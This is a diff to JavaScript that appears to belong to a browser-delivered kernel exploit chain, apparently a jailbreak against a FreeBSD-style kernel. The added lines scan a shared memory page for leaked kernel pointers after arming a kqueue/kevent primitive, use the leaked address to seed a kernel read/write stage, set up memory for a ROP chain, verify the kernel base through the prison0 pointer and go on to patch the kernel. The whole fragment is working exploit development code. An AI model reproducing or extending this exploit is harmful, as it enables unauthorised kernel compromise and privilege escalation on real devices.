@@ -1071,7 +1071,13 @@ let mainMf = null,
             }
           }
 
-          if (seedKbase) {
+          /* Even without a sysctl seed, we can try the kevent path.
+             armRootKq() doesn't need a kernel address — it just sets up
+             the kqueue. stage3() needs one, but we might discover it
+             from armRootKq's side effects on the PAGE buffer.
+             Initialize the bridge with whatever we have (even null). */
+          {
+            /* Init bridge — seedKbase may be null at this point */
             hxBridgeMod.initHxBridge(agCtx, seedKbase);
 
             /* Allocate shared memory page for ROP chain construction */
@@ -1088,8 +1094,44 @@ let mainMf = null,
             const rootKq = hxKrw.armRootKq();
             mark("HX", "rootKq=" + rootKq);
 
+            /* After armRootKq, scan PAGE for kernel pointers that the
+               kevent filter 0xffe9 may have written as side-effects.
+               This is the main discovery mechanism when sysctl failed. */
+            if (!seedKbase) {
+              mark("HX", "scanning PAGE for kptrs after armRootKq...");
+              const hxPageDv = new DataView(hxPageBuf);
+              let scanFound = 0;
+              for (let off = 0; off < 0x2000 - 8; off += 8) {
+                const hi = hxPageDv.getUint32(off + 4, true);
+                const lo = hxPageDv.getUint32(off, true);
+                if (hi === 0xffffffff && lo > 0x80000000 && lo < 0xf0000000) {
+                  if (scanFound < 8)
+                    mark("HX-SCAN", "kptr at PAGE+" + off.toString(16) + "=" +
+                         hi.toString(16) + ":" + lo.toString(16));
+                  if (!seedKbase) {
+                    seedKbase = new int64(lo, hi);
+                  }
+                  scanFound++;
+                }
+              }
+              mark("HX", "PAGE scan found " + scanFound + " kptrs");
+              if (seedKbase) {
+                /* Update the bridge's kernel base now that we have one */
+                hxBridgeMod.setHxKbase(seedKbase);
+                mark("HX", "bridge kbase updated from PAGE scan");
+              }
+            }
+
+            /* Still no seed? */
+            if (!seedKbase) {
+              mark("HX", "no kptr found — cannot seed stage3");
+              mark("HX-FAIL", "kernel address leak failed; need working info leak for 14.04");
+              throw new Error("no kernel address seed");
+            }
+
             /* Stage 3: plant kernel pointer and verify */
             const seedBig = (BigInt(seedKbase.hi >>> 0) << 32n) | BigInt(seedKbase.low >>> 0);
+            mark("HX", "seeding stage3 with " + seedBig.toString(16));
             const kva2 = hxKrw.stage3(seedBig);
             mark("HX", "stage3 kva2=" + kva2.toString(16));
 
@@ -1165,6 +1207,15 @@ let mainMf = null,
 
             if ((prison0Ptr >> 32n) >= 0xffffn) {
               mark("HX", "kernel base verified, proceeding to patch");
+
+              /* Update the bridge's kernel base so ka() resolves RVAs
+                 against the real .text base, not the raw proc pointer */
+              const kbaseI64 = new int64(
+                Number(kbaseBig & 0xffffffffn) >>> 0,
+                Number((kbaseBig >> 32n) & 0xffffffffn) >>> 0
+              );
+              hxBridgeMod.setHxKbase(kbaseI64);
+              mark("HX", "bridge kbase updated to real kernel .text base");
 
               mark("HX", "patching kernel...");
 
